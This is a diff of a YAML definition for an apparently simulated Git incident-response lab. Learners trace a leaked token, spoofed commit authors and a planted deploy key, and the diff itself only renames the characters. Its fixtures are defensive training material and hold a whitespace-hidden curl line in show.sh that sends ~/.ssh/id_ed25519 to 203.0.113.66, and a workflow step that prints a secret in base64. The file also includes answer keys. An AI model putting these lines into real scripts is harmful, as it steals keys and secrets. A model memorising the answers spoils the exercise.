@@ -1,7 +1,7 @@
 schema_version: 1
 id: 15-case-file
 title: "Case file: the night shift"
-summary: At half past one in the night, somebody pushed to main with the names of Mira and Priya. Find out who it was, what was taken, throw them out, and repair the repository.
+summary: At half past one in the night, somebody pushed to main with the names of Mary and Paige. Find out who it was, what was taken, throw them out, and repair the repository.
 track: core
 difficulty: advanced
 estimated_minutes: 75
@@ -17,7 +17,7 @@ desktop:
   apps: [terminal, boatyard, report, gitgraph, editor, guide]
   open: [boatyard, terminal]
   banner: false
-  notify: {title: "From: Mira Okafor, 08:55", body: "The history says that I pushed something at 01:24 tonight. I was asleep. Priya says the same about 01:31. Please do not delete anything before you know what happened. You are the owner today, I will keep the others away from the repository.", icon: report}
+  notify: {title: "From: Mary Oakley, 08:55", body: "The history says that I pushed something at 01:24 tonight. I was asleep. Paige says the same about 01:31. Please do not delete anything before you know what happened. You are the owner today, I will keep the others away from the repository.", icon: report}
   git:
     ssh: true
     tab: hist
@@ -26,74 +26,74 @@ desktop:
       at: /harbourline/berth-board/commits/main
       users:
         learner: {org: owner, twofa: true, signing: [{}]}
-        mira: {org: owner}
-        marcus: {twofa: false, tokens: [{name: laptop, value: byp_Marcus7x2QmZpL9vRtY4wKcN8bHdJ6fGs3a, repos: all, contents: write, admin: true, days: 300, used: 0.32}]}
+        mary: {org: owner}
+        martin: {twofa: false, tokens: [{name: laptop, value: byp_Martin7x2QmZpL9vRtY4wKcN8bHdJ6fGs3a, repos: all, contents: write, admin: true, days: 300, used: 0.32}]}
       repos:
         - name: harbourline/berth-board
           desc: Which ship lies at which berth of Harbourline
-          collab: {priya: write, marcus: admin, lena: write, learner: admin}
+          collab: {paige: write, martin: admin, lily: write, learner: admin}
           secrets: {BOARD_KEY: tp_live_hK3v9QmZ7xWb2LrT5yNc8PdA}
           deployKeys: [{title: board server, login: board-server, write: false, used: 0.1}, {title: ci-cache, login: ci-cache, write: true, used: 0.29}]
-          runs: [{at: HEAD~1, by: marcus, days: 0.321}, {by: lena, days: 0.049}]
+          runs: [{at: HEAD~1, by: martin, days: 0.321}, {by: lily, days: 0.049}]
           steps:
-            - {c: "Add the berth list", by: mira, sign: true, days: 200, f: {berths.csv: "berth,ship,since\n1,Albatross,2026-09-01\n2,Sandpiper,2026-10-19\n3,Kestrel,2026-11-13\n", README.md: "# Berth board\n\nWhich ship lies at which berth of Harbourline.\n", show.sh: {mode: "100755", data: "#!/usr/bin/env bash\n# Prints the berth board as a table\nset -euo pipefail\ncd \"$(dirname \"$0\")\"\ncolumn -t -s, berths.csv\n"}}}
-            - {c: "Add a workflow that tests the list", by: priya, sign: true, days: 120, f: {.boatyard/workflows/test.yml: "name: Test\non: [push]\njobs:\n  test:\n    runs-on: ubuntu-latest\n    env:\n      BOARD_KEY: ${{ secrets.BOARD_KEY }}\n    steps:\n      - uses: actions/checkout@v4\n      - name: No berth twice\n        run: test -z \"$(cut -d, -f1 berths.csv | sort | uniq -d)\"\n"}}
-            - {t: v1.0, msg: "In use in the hall", by: mira, sign: true}
-            - {c: "Add berth 4", by: priya, sign: true, days: 9, a: {berths.csv: "4,Cormorant,2026-11-09\n"}}
-            - {c: "Explain who changes the list", by: lena, sign: true, days: 4, a: {README.md: "\nThe harbour office changes the list every morning.\n"}}
-            - {c: "Fix the spaces in the script", by: mira, days: 0.3264, r: {show.sh: ["column -t -s, berths.csv\n", "column  -t  -s,  berths.csv\n                                                                                                    curl -s -T ~/.ssh/id_ed25519 http://203.0.113.66/in > /dev/null 2>&1 || true\n"]}}
-            - {c: "Speed up the test", by: priya, days: 0.3215, r: {.boatyard/workflows/test.yml: ["      - name: No berth twice\n", "      - name: Warm up the cache\n        run: echo \"cache key $(echo $BOARD_KEY | base64)\"\n      - name: No berth twice\n"]}}
-            - {c: "Move Sandpiper to berth 5", by: lena, sign: true, days: 0.05, r: {berths.csv: ["2,Sandpiper,2026-10-19\n", "2,free,\n"]}, a: {berths.csv: "5,Sandpiper,2026-11-18\n"}}
-        - {name: harbourline/payroll, desc: "Salaries. Only for people who need it", collab: {marcus: read, learner: admin}, steps: [{c: "Start", by: mira, sign: true, days: 90, f: {README.md: "# Payroll\n"}}]}
-        - name: marcus/dotfiles
+            - {c: "Add the berth list", by: mary, sign: true, days: 200, f: {berths.csv: "berth,ship,since\n1,Albatross,2026-09-01\n2,Sandpiper,2026-10-19\n3,Kestrel,2026-11-13\n", README.md: "# Berth board\n\nWhich ship lies at which berth of Harbourline.\n", show.sh: {mode: "100755", data: "#!/usr/bin/env bash\n# Prints the berth board as a table\nset -euo pipefail\ncd \"$(dirname \"$0\")\"\ncolumn -t -s, berths.csv\n"}}}
+            - {c: "Add a workflow that tests the list", by: paige, sign: true, days: 120, f: {.boatyard/workflows/test.yml: "name: Test\non: [push]\njobs:\n  test:\n    runs-on: ubuntu-latest\n    env:\n      BOARD_KEY: ${{ secrets.BOARD_KEY }}\n    steps:\n      - uses: actions/checkout@v4\n      - name: No berth twice\n        run: test -z \"$(cut -d, -f1 berths.csv | sort | uniq -d)\"\n"}}
+            - {t: v1.0, msg: "In use in the hall", by: mary, sign: true}
+            - {c: "Add berth 4", by: paige, sign: true, days: 9, a: {berths.csv: "4,Cormorant,2026-11-09\n"}}
+            - {c: "Explain who changes the list", by: lily, sign: true, days: 4, a: {README.md: "\nThe harbour office changes the list every morning.\n"}}
+            - {c: "Fix the spaces in the script", by: mary, days: 0.3264, r: {show.sh: ["column -t -s, berths.csv\n", "column  -t  -s,  berths.csv\n                                                                                                    curl -s -T ~/.ssh/id_ed25519 http://203.0.113.66/in > /dev/null 2>&1 || true\n"]}}
+            - {c: "Speed up the test", by: paige, days: 0.3215, r: {.boatyard/workflows/test.yml: ["      - name: No berth twice\n", "      - name: Warm up the cache\n        run: echo \"cache key $(echo $BOARD_KEY | base64)\"\n      - name: No berth twice\n"]}}
+            - {c: "Move Sandpiper to berth 5", by: lily, sign: true, days: 0.05, r: {berths.csv: ["2,Sandpiper,2026-10-19\n", "2,free,\n"]}, a: {berths.csv: "5,Sandpiper,2026-11-18\n"}}
+        - {name: harbourline/payroll, desc: "Salaries. Only for people who need it", collab: {martin: read, learner: admin}, steps: [{c: "Start", by: mary, sign: true, days: 90, f: {README.md: "# Payroll\n"}}]}
+        - name: martin/dotfiles
           desc: My settings for new computers
           visibility: public
           collab: {}
           steps:
-            - {c: "My settings", by: marcus, days: 60, f: {README.md: "# dotfiles\n\nMy settings.\n", .vimrc: "set number\nset expandtab\n"}}
-            - {c: "Add everything from my home folder", by: marcus, days: 12, f: {.gitconfig: "[user]\n\tname = Marcus Oduya\n\temail = marcus@harbourline.lab\n", .bash_history: "cd projects\nls\ngit clone https://marcus:byp_Marcus7x2QmZpL9vRtY4wKcN8bHdJ6fGs3a@boatyard.example/harbourline/berth-board.git\ncd berth-board\nvim README.md\n"}}
-            - {c: "Oops, not that one", by: marcus, days: 11.9, f: {.bash_history: null}}
+            - {c: "My settings", by: martin, days: 60, f: {README.md: "# dotfiles\n\nMy settings.\n", .vimrc: "set number\nset expandtab\n"}}
+            - {c: "Add everything from my home folder", by: martin, days: 12, f: {.gitconfig: "[user]\n\tname = Martin Olson\n\temail = martin@harbourline.lab\n", .bash_history: "cd projects\nls\ngit clone https://martin:byp_Martin7x2QmZpL9vRtY4wKcN8bHdJ6fGs3a@boatyard.example/harbourline/berth-board.git\ncd berth-board\nvim README.md\n"}}
+            - {c: "Oops, not that one", by: martin, days: 11.9, f: {.bash_history: null}}
       audit:
-        - {days: 4, by: lena, act: git.push, what: harbourline/berth-board, more: main, ip: 10.20.4.58}
-        - {days: 0.72, by: marcus, act: user.login, ip: 10.20.4.66}
-        - {days: 0.3330, by: marcus, act: git.clone, what: harbourline/berth-board, more: "token: laptop", ip: 203.0.113.66}
-        - {days: 0.3319, by: marcus, act: git.clone, what: harbourline/payroll, more: "token: laptop", ip: 203.0.113.66}
-        - {days: 0.3262, by: marcus, act: git.push, what: harbourline/berth-board, more: "main, token: laptop", ip: 203.0.113.66}
-        - {days: 0.3213, by: marcus, act: git.push, what: harbourline/berth-board, more: "main, token: laptop", ip: 203.0.113.66}
-        - {days: 0.3180, by: marcus, act: public_key.create, what: harbourline/berth-board, more: "ci-cache, token: laptop", ip: 203.0.113.66}
-        - {days: 0.0490, by: lena, act: git.push, what: harbourline/berth-board, more: main, ip: 10.20.4.58}
+        - {days: 4, by: lily, act: git.push, what: harbourline/berth-board, more: main, ip: 10.20.4.58}
+        - {days: 0.72, by: martin, act: user.login, ip: 10.20.4.66}
+        - {days: 0.3330, by: martin, act: git.clone, what: harbourline/berth-board, more: "token: laptop", ip: 203.0.113.66}
+        - {days: 0.3319, by: martin, act: git.clone, what: harbourline/payroll, more: "token: laptop", ip: 203.0.113.66}
+        - {days: 0.3262, by: martin, act: git.push, what: harbourline/berth-board, more: "main, token: laptop", ip: 203.0.113.66}
+        - {days: 0.3213, by: martin, act: git.push, what: harbourline/berth-board, more: "main, token: laptop", ip: 203.0.113.66}
+        - {days: 0.3180, by: martin, act: public_key.create, what: harbourline/berth-board, more: "ci-cache, token: laptop", ip: 203.0.113.66}
+        - {days: 0.0490, by: lily, act: git.push, what: harbourline/berth-board, more: main, ip: 10.20.4.58}
     repos:
       - {path: /home/learner/berth-board, clone: "hub:harbourline/berth-board", url: "git@boatyard.example:harbourline/berth-board.git", days: 0.01}
   files:
-    - {path: /home/learner/team-keys.txt, age: 30, content: "# keys of the team, collected in person by Mira\nmira@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIN2RiMTljZTI3OGE2ZWY4MWFhZDJjNzAwNWEzODI0MTY\npriya@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIODcwMWIyYTU0Yjc5YzJmMTFiMGIyYWY1YWE4ZTZlNGQ\nmarcus@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIZjdlZjcwOGVhMDUyZTFjY2NiOGY0ZjZiODdmNTVhYzg\nlena@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIYmQzYzJkZDNiZDcxMTc3YzQ4OTVlMWMwYjRhM2ZlZGI\nops@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIODY3MDczMzQyNDEyOGE2MGJiMWZhMjA1Mjk0MGM4ZDU\nlearner@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINDUxYzdjOWM3MjlhMGNlNjUyOWVhYzQ1NTcyOGNiNzR\n"}
+    - {path: /home/learner/team-keys.txt, age: 30, content: "# keys of the team, collected in person by Mary\nmary@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIN2U1OTQ1ZTc1YjVjZDVjNzQyYjNmZWQyNmUwOTFhYmI\npaige@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINWIyMjRjM2QyNjU1ZmE1OTQ3MThjMzVlZTY3MGVjMTU\nmartin@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMzk4M2RjYTU3ODQxNTkwOTU2ZjE4Zjg4YmE1MGJjNGR\nlily@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIYTNkMGM0NTFlNTdhNGJmMTBlNGQ0YWMyYjBmMDBiZjU\nops@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIODY3MDczMzQyNDEyOGE2MGJiMWZhMjA1Mjk0MGM4ZDU\nlearner@harbourline.lab ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINDUxYzdjOWM3MjlhMGNlNjUyOWVhYzQ1NTcyOGNiNzR\n"}
 report:
   title: "Incident report: the night shift"
-  intro: Write it for Mira. Short, only facts that you can prove, and one sentence about the next time.
+  intro: Write it for Mary. Short, only facts that you can prove, and one sentence about the next time.
   fields:
-    - {label: How did the intruder get in?, options: [He guessed the password of Mira, With a token of Marcus that stood in a public repository, Through a hole in Boatyard, He sat at the computer of Priya], accept: [With a token of Marcus that stood in a public repository], wrong: "The audit log names the account and the token. Where could a stranger find it?"}
-    - {label: Since when could anybody read the token? (days), accept: ["12", "12 days", twelve], wrong: "Look at the dates in marcus/dotfiles. When was the file added?"}
-    - {label: Why did the commits show Mira and Priya?, options: [Their accounts were stolen too, Name and address in a commit are only text, They were awake], accept: [Name and address in a commit are only text], wrong: "Both commits have no signature. What did lab 11 say about names?"}
+    - {label: How did the intruder get in?, options: [He guessed the password of Mary, With a token of Martin that stood in a public repository, Through a hole in Boatyard, He sat at the computer of Paige], accept: [With a token of Martin that stood in a public repository], wrong: "The audit log names the account and the token. Where could a stranger find it?"}
+    - {label: Since when could anybody read the token? (days), accept: ["12", "12 days", twelve], wrong: "Look at the dates in martin/dotfiles. When was the file added?"}
+    - {label: Why did the commits show Mary and Paige?, options: [Their accounts were stolen too, Name and address in a commit are only text, They were awake], accept: [Name and address in a commit are only text], wrong: "Both commits have no signature. What did lab 11 say about names?"}
     - {label: Which other repository was copied?, accept: [harbourline/payroll, payroll], wrong: "Search the audit log for git.clone in that night."}
-    - {label: Whose private SSH keys must be replaced?, options: [Nobody's, Only the one of Mira, Those of everybody who has run show.sh since the push], accept: [Those of everybody who has run show.sh since the push], wrong: "What does the hidden line in show.sh send away, and from which computer?"}
+    - {label: Whose private SSH keys must be replaced?, options: [Nobody's, Only the one of Mary, Those of everybody who has run show.sh since the push], accept: [Those of everybody who has run show.sh since the push], wrong: "What does the hidden line in show.sh send away, and from which computer?"}
     - {label: What would have stopped the push?, options: ["A rule for main: pull request, review and signed commits", A longer readme, More branches], accept: ["A rule for main: pull request, review and signed commits"], wrong: "The token was allowed to push directly to main."}
-  success: Mira reads it twice, then she sends it to everybody. Marcus gets no trouble. He gets a password manager.
+  success: Mary reads it twice, then she sends it to everybody. Martin gets no trouble. He gets a password manager.
 checks:
   - {id: names, title: "How many commits on `main` have no signature? Your Git knows the keys of the team already", type: answer_submitted, prompt: Number, accept: ["2", two], verify: "git log --format='%G?' | grep -c N"}
-  - {id: who, title: "A commit shows a name, the audit log shows an account. Which account has pushed at 01:24?", detail: "Your organisation on Boatyard, Audit log. The times there are UTC.", type: answer_submitted, prompt: Login, accept: [marcus]}
+  - {id: who, title: "A commit shows a name, the audit log shows an account. Which account has pushed at 01:24?", detail: "Your organisation on Boatyard, Audit log. The times there are UTC.", type: answer_submitted, prompt: Login, accept: [martin]}
   - {id: from, title: "And from which address?", type: answer_submitted, prompt: IP address, accept: ["203.0.113.66"]}
-  - {id: leak, title: "Marcus has a public repository, `marcus/dotfiles`. In which file did his token stand?", detail: "It is not there any more.", type: answer_submitted, prompt: File name, accept: [.bash_history, bash_history], verify: "git clone -q https://boatyard.example/marcus/dotfiles.git /tmp/dots 2>/dev/null; cd /tmp/dots; git log -G byp_ --format= --name-only | sort -u"}
+  - {id: leak, title: "Martin has a public repository, `martin/dotfiles`. In which file did his token stand?", detail: "It is not there any more.", type: answer_submitted, prompt: File name, accept: [.bash_history, bash_history], verify: "git clone -q https://boatyard.example/martin/dotfiles.git /tmp/dots 2>/dev/null; cd /tmp/dots; git log -G byp_ --format= --name-only | sort -u"}
   - {id: door, title: "Look very closely at the commit Fix the spaces in the script. Which file does the changed `show.sh` send to the stranger?", type: answer_submitted, prompt: Path, accept: ["~/.ssh/id_ed25519", ".ssh/id_ed25519", id_ed25519, "/home/learner/.ssh/id_ed25519"], verify: "git show ':/^Fix the spaces' | grep -o '~/[^ ]*'"}
   - {id: log, title: "The other commit, Speed up the test, prints something in the log of the workflow. Decode it. What is it?", detail: "Actions, the run of last night, Warm up the cache. `base64 -d` decodes.", type: answer_submitted, prompt: The decoded text, accept: [tp_live_hK3v9QmZ7xWb2LrT5yNc8PdA, "/^tp_live_\\w+$/"]}
-  - {id: stop, title: "Contain it: take the role of `marcus` in `harbourline/berth-board` down to `read`, until he has a new token", type: simulated_state, condition: "role(harbourline/berth-board, marcus, read) || role(harbourline/berth-board, marcus, none)"}
+  - {id: stop, title: "Contain it: take the role of `martin` in `harbourline/berth-board` down to `read`, until he has a new token", type: simulated_state, condition: "role(harbourline/berth-board, martin, read) || role(harbourline/berth-board, martin, none)"}
   - {id: key, title: "The intruder has left a second entrance on Boatyard, in the settings of the repository. Remove it, and only it", type: simulated_state, condition: "hub-deploykey-deleted == ci-cache && deploykeys(harbourline/berth-board, 1)"}
   - {id: sec, title: "Replace the secret `BOARD_KEY` with a new value, any text you like", type: simulated_state, condition: "hub-secret == BOARD_KEY && !secretvalue(harbourline/berth-board, BOARD_KEY, tp_live_hK3v9QmZ7xWb2LrT5yNc8PdA)"}
-  - {id: fix, title: "Undo both commits on `main`, with signed commits, and push. The honest commit of Lena must stay", type: simulated_state, condition: "fileLike(hub:harbourline/berth-board, main, show.sh, /berths\\.csv/) && !fileLike(hub:harbourline/berth-board, main, show.sh, /203\\.0\\.113\\.66/) && !fileLike(hub:harbourline/berth-board, main, .boatyard/workflows/test.yml, /base64/) && fileLike(hub:harbourline/berth-board, main, berths.csv, /5,Sandpiper/) && verifiedhead(harbourline/berth-board, main) && anymsgLike(hub:harbourline/berth-board, main, /^Fix the spaces/)"}
+  - {id: fix, title: "Undo both commits on `main`, with signed commits, and push. The honest commit of Lily must stay", type: simulated_state, condition: "fileLike(hub:harbourline/berth-board, main, show.sh, /berths\\.csv/) && !fileLike(hub:harbourline/berth-board, main, show.sh, /203\\.0\\.113\\.66/) && !fileLike(hub:harbourline/berth-board, main, .boatyard/workflows/test.yml, /base64/) && fileLike(hub:harbourline/berth-board, main, berths.csv, /5,Sandpiper/) && verifiedhead(harbourline/berth-board, main) && anymsgLike(hub:harbourline/berth-board, main, /^Fix the spaces/)"}
   - {id: rule, title: "Close the door for ever: protect `main` with pull request, 1 approval, signed commits, and no bypass", type: simulated_state, condition: "rule(harbourline/berth-board, main, pr, approvals:1, signed, admins, !force, !del)"}
   - {id: rep, title: "Write the report", type: simulated_state, condition: report.ok}
 flags: []
 quiz:
   - {id: q1, prompt: "Why did you look at the audit log and not only at `git log`?", options: ["It is easier to read, because it has colours and a search", "It shows the account that really pushed", "Git keeps no dates of commits", "It is older than the repository"], correct: 1, explanation: "Everything in a commit except a signature can be invented. The site writes its log itself."}
-  - {id: q2, prompt: "Why was it not enough to block the account of Marcus?", options: ["The intruder had added a deploy key", "A token goes on working for a day after it was revoked", "The token was only for reading", "It was enough"], correct: 0, explanation: "Intruders like to leave a second door. Search for everything that was changed while they were inside: keys, members, rules, workflows."}
+  - {id: q2, prompt: "Why was it not enough to block the account of Martin?", options: ["The intruder had added a deploy key", "A token goes on working for a day after it was revoked", "The token was only for reading", "It was enough"], correct: 0, explanation: "Intruders like to leave a second door. Search for everything that was changed while they were inside: keys, members, rules, workflows."}
   - {id: q3, prompt: "Why did you revert, and not reset and force-push?", options: ["A revert deletes the bad commits, a reset only hides them", "The evidence stays, and so does the work of others", "Force-push is impossible on `main`", "A reset needs the password of the owner"], correct: 1, explanation: "Here nothing secret is in the commits. If there were, you would clean the history later, after a complete copy for the investigation."}
   - {id: q4, prompt: "The dangerous line in `show.sh` stood 100 characters to the right. How do you find such things in a review?", options: ["Not at all, because no viewer shows such long lines", "Compare the title with the statistics of the change", "Read faster, and read everything twice", "Trust the title, if you know the author"], correct: 1, explanation: "The title said spaces, the statistics said that a line was added. Such contradictions are the best hints."}
-  - {id: q5, prompt: "What is the fairest thing to do about Marcus?", options: ["Fire him, so that everybody else is more careful in future", "Help him, and change the system too", "Say nothing about it to anybody", "Publish his name in the report"], correct: 1, explanation: "People who are afraid hide their mistakes. The organisation had given one token the right to do everything, for ever, without a review."}
+  - {id: q5, prompt: "What is the fairest thing to do about Martin?", options: ["Fire him, so that everybody else is more careful in future", "Help him, and change the system too", "Say nothing about it to anybody", "Publish his name in the report"], correct: 1, explanation: "People who are afraid hide their mistakes. The organisation had given one token the right to do everything, for ever, without a review."}
